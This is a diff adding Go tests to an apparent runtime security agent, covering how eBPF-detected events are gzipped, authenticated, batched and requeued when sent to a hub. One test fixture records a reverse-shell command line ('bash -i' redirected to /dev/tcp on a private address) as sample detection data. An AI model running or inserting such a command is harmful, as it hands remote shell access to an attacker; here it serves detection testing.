@@ -14,12 +14,14 @@ import (
 	"reflect"
 	"strconv"
 	"strings"
+	"sync"
 	"sync/atomic"
 	"testing"
 	"time"
 
 	"github.com/lilfrogdev/vulnfrog/internal/collectors"
 	"github.com/lilfrogdev/vulnfrog/internal/config"
+	"github.com/lilfrogdev/vulnfrog/internal/ebpf"
 	"github.com/lilfrogdev/vulnfrog/internal/models"
 )
 
@@ -624,4 +626,281 @@ func TestRunFlagsPreserveConfigWhenUnset(t *testing.T) {
 	if cfg.LogCursorFile != "/var/lib/vulnfrog/configured.cursor.json" {
 		t.Errorf("LogCursorFile = %q, want config value preserved", cfg.LogCursorFile)
 	}
+}
+
+func testRuntimeEvents() []models.RuntimeEvent {
+	return []models.RuntimeEvent{
+		{
+			Timestamp: time.Date(2026, 12, 7, 1, 2, 3, 0, time.UTC),
+			Kind:      models.RuntimeKindExec,
+			Severity:  models.SeverityHigh,
+			RuleID:    "runtime-reverse-shell",
+			PID:       4242,
+			PPID:      1,
+			UID:       0,
+			Comm:      "bash",
+			Exe:       "/bin/bash",
+			Args:      "bash -i >& /dev/tcp/10.0.0.9/4444 0>&1",
+		},
+		{
+			Timestamp: time.Date(2026, 12, 7, 1, 2, 4, 0, time.UTC),
+			Kind:      models.RuntimeKindNetConnect,
+			Severity:  models.SeverityMedium,
+			PID:       4243,
+			Comm:      "curl",
+			DestIP:    "10.0.0.9",
+			DestPort:  4444,
+		},
+	}
+}
+
+func TestClientSubmitRuntimeEvents(t *testing.T) {
+	want := RuntimeResponse{Accepted: 2, FindingsCreated: 1}
+	srv, requests := captureServer(t, http.StatusOK, want)
+	client := NewClient(srv.URL, "secret-token", false)
+
+	req := RuntimeRequest{Events: testRuntimeEvents()}
+	got, err := client.SubmitRuntimeEvents(context.Background(), req)
+	if err != nil {
+		t.Fatalf("SubmitRuntimeEvents() error = %v", err)
+	}
+	if got != want {
+		t.Fatalf("SubmitRuntimeEvents() = %+v, want %+v", got, want)
+	}
+
+	captured := <-requests
+	if captured.method != http.MethodPost {
+		t.Errorf("method = %s, want POST", captured.method)
+	}
+	if captured.path != runtimePath {
+		t.Errorf("path = %s, want %s", captured.path, runtimePath)
+	}
+	if ct := captured.header.Get("Content-Type"); ct != "application/json" {
+		t.Errorf("Content-Type = %q, want application/json", ct)
+	}
+	if ce := captured.header.Get("Content-Encoding"); ce != "gzip" {
+		t.Errorf("Content-Encoding = %q, want gzip", ce)
+	}
+	if auth := captured.header.Get("Authorization"); auth != "Bearer secret-token" {
+		t.Errorf("Authorization = %q, want Bearer secret-token", auth)
+	}
+
+	zr, err := gzip.NewReader(bytes.NewReader(captured.body))
+	if err != nil {
+		t.Fatalf("gzip.NewReader: %v", err)
+	}
+	raw, err := io.ReadAll(zr)
+	if err != nil {
+		t.Fatalf("read gzip body: %v", err)
+	}
+	var sent RuntimeRequest
+	if err := json.Unmarshal(raw, &sent); err != nil {
+		t.Fatalf("decode gzip body: %v", err)
+	}
+	if !reflect.DeepEqual(sent, req) {
+		t.Fatalf("sent request = %+v, want %+v", sent, req)
+	}
+}
+
+func TestShipRuntimeEventsRequeuesOnHubFailure(t *testing.T) {
+	events := testRuntimeEvents()
+	var fail int32 = 1
+	var shipped int32
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		if atomic.LoadInt32(&fail) == 1 {
+			w.WriteHeader(http.StatusUnauthorized)
+			_, _ = w.Write([]byte(`{"error":"unauthorized"}`))
+			return
+		}
+		zr, err := gzip.NewReader(r.Body)
+		if err != nil {
+			t.Errorf("gzip.NewReader: %v", err)
+			w.WriteHeader(http.StatusBadRequest)
+			return
+		}
+		defer zr.Close()
+		raw, err := io.ReadAll(zr)
+		if err != nil {
+			t.Errorf("read gzip body: %v", err)
+			w.WriteHeader(http.StatusBadRequest)
+			return
+		}
+		var req RuntimeRequest
+		if err := json.Unmarshal(raw, &req); err != nil {
+			t.Errorf("decode gzip body: %v", err)
+			w.WriteHeader(http.StatusBadRequest)
+			return
+		}
+		atomic.AddInt32(&shipped, int32(len(req.Events)))
+		w.Header().Set("Content-Type", "application/json")
+		_ = json.NewEncoder(w).Encode(RuntimeResponse{Accepted: len(req.Events)})
+	}))
+	defer srv.Close()
+
+	client := NewClient(srv.URL, "secret-token", false)
+	sensor := ebpf.NewSensor(ebpf.SensorOptions{MaxBuffer: 100})
+	for _, evt := range events {
+		sensor.Enqueue(evt)
+	}
+
+	if err := shipRuntimeEvents(context.Background(), sensor, client); err == nil {
+		t.Fatal("shipRuntimeEvents() error = nil, want hub failure")
+	}
+	atomic.StoreInt32(&fail, 0)
+	if err := shipRuntimeEvents(context.Background(), sensor, client); err != nil {
+		t.Fatalf("retry shipRuntimeEvents() error = %v", err)
+	}
+	if got := atomic.LoadInt32(&shipped); got != int32(len(events)) {
+		t.Fatalf("shipped %d events after retry, want %d", got, len(events))
+	}
+	if got := sensor.DrainEvents(); len(got) != 0 {
+		t.Fatalf("sensor still buffered %d events after retry", len(got))
+	}
+}
+
+func TestClientSubmitRuntimeEventsRequiresToken(t *testing.T) {
+	client := NewClient("http://127.0.0.1:1", "", false)
+	if _, err := client.SubmitRuntimeEvents(context.Background(), RuntimeRequest{}); err == nil {
+		t.Fatal("SubmitRuntimeEvents() error = nil, want missing token error")
+	}
+}
+
+func TestRunFlagsRuntimeSensorOptIn(t *testing.T) {
+	fs, rv := newRunFlagSet()
+	if err := fs.Parse(nil); err != nil {
+		t.Fatalf("parse: %v", err)
+	}
+	if *rv.runtimeInterval != 30*time.Second {
+		t.Errorf("runtime-interval default = %s, want 30s", *rv.runtimeInterval)
+	}
+	cfg := config.DefaultAgentConfig()
+	cfg.RuntimeInterval = 0
+	rv.apply(fs, &cfg)
+	if cfg.EBPFEnabled {
+		t.Error("EBPFEnabled = true by default, want false")
+	}
+	if cfg.RuntimeInterval != 30*time.Second {
+		t.Errorf("RuntimeInterval = %s, want 30s fallback", cfg.RuntimeInterval)
+	}
+
+	fs2, rv2 := newRunFlagSet()
+	if err := fs2.Parse([]string{"--enable-ebpf", "--runtime-interval", "15s"}); err != nil {
+		t.Fatalf("parse opt-in flags: %v", err)
+	}
+	cfg2 := config.DefaultAgentConfig()
+	rv2.apply(fs2, &cfg2)
+	if !cfg2.EBPFEnabled {
+		t.Error("EBPFEnabled = false after --enable-ebpf, want true")
+	}
+	if cfg2.RuntimeInterval != 15*time.Second {
+		t.Errorf("RuntimeInterval = %s, want 15s", cfg2.RuntimeInterval)
+	}
+}
+
+func TestShipRuntimeEvents(t *testing.T) {
+	events := testRuntimeEvents()
+
+	t.Run("ships and drains buffered events", func(t *testing.T) {
+		srv, requests := captureServer(t, http.StatusOK, RuntimeResponse{Accepted: len(events)})
+		client := NewClient(srv.URL, "secret-token", false)
+		sensor := ebpf.NewSensor(ebpf.SensorOptions{})
+		for _, evt := range events {
+			sensor.Enqueue(evt)
+		}
+
+		if err := shipRuntimeEvents(context.Background(), sensor, client); err != nil {
+			t.Fatalf("shipRuntimeEvents() error = %v", err)
+		}
+
+		captured := <-requests
+		if captured.path != runtimePath {
+			t.Errorf("path = %s, want %s", captured.path, runtimePath)
+		}
+		if ce := captured.header.Get("Content-Encoding"); ce != "gzip" {
+			t.Errorf("Content-Encoding = %q, want gzip", ce)
+		}
+		zr, err := gzip.NewReader(bytes.NewReader(captured.body))
+		if err != nil {
+			t.Fatalf("gzip.NewReader: %v", err)
+		}
+		raw, err := io.ReadAll(zr)
+		if err != nil {
+			t.Fatalf("read gzip body: %v", err)
+		}
+		var sent RuntimeRequest
+		if err := json.Unmarshal(raw, &sent); err != nil {
+			t.Fatalf("decode gzip body: %v", err)
+		}
+		if !reflect.DeepEqual(sent.Events, events) {
+			t.Fatalf("sent events = %+v, want %+v", sent.Events, events)
+		}
+		if got := sensor.DrainEvents(); len(got) != 0 {
+			t.Errorf("sensor still buffered %d events after ship", len(got))
+		}
+	})
+
+	t.Run("no-op when empty", func(t *testing.T) {
+		var requests int32
+		srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+			atomic.AddInt32(&requests, 1)
+			w.WriteHeader(http.StatusOK)
+		}))
+		defer srv.Close()
+		client := NewClient(srv.URL, "secret-token", false)
+		sensor := ebpf.NewSensor(ebpf.SensorOptions{})
+
+		if err := shipRuntimeEvents(context.Background(), sensor, client); err != nil {
+			t.Fatalf("shipRuntimeEvents() error = %v", err)
+		}
+		if got := atomic.LoadInt32(&requests); got != 0 {
+			t.Errorf("submissions = %d, want 0", got)
+		}
+	})
+
+	t.Run("batches up to 500 events", func(t *testing.T) {
+		var mu sync.Mutex
+		var sizes []int
+		srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+			zr, err := gzip.NewReader(r.Body)
+			if err != nil {
+				t.Errorf("gzip.NewReader: %v", err)
+				w.WriteHeader(http.StatusBadRequest)
+				return
+			}
+			defer zr.Close()
+			raw, err := io.ReadAll(zr)
+			if err != nil {
+				t.Errorf("read gzip body: %v", err)
+				w.WriteHeader(http.StatusBadRequest)
+				return
+			}
+			var req RuntimeRequest
+			if err := json.Unmarshal(raw, &req); err != nil {
+				t.Errorf("decode gzip body: %v", err)
+				w.WriteHeader(http.StatusBadRequest)
+				return
+			}
+			mu.Lock()
+			sizes = append(sizes, len(req.Events))
+			mu.Unlock()
+			w.Header().Set("Content-Type", "application/json")
+			_ = json.NewEncoder(w).Encode(RuntimeResponse{Accepted: len(req.Events)})
+		}))
+		defer srv.Close()
+		client := NewClient(srv.URL, "secret-token", false)
+		sensor := ebpf.NewSensor(ebpf.SensorOptions{MaxBuffer: 2000})
+		for i := 0; i < 1205; i++ {
+			sensor.Enqueue(models.RuntimeEvent{PID: uint32(i + 1)})
+		}
+
+		if err := shipRuntimeEvents(context.Background(), sensor, client); err != nil {
+			t.Fatalf("shipRuntimeEvents() error = %v", err)
+		}
+		mu.Lock()
+		got := append([]int(nil), sizes...)
+		mu.Unlock()
+		if want := []int{500, 500, 205}; !reflect.DeepEqual(got, want) {
+			t.Fatalf("batch sizes = %v, want %v", got, want)
+		}
+	})
 }
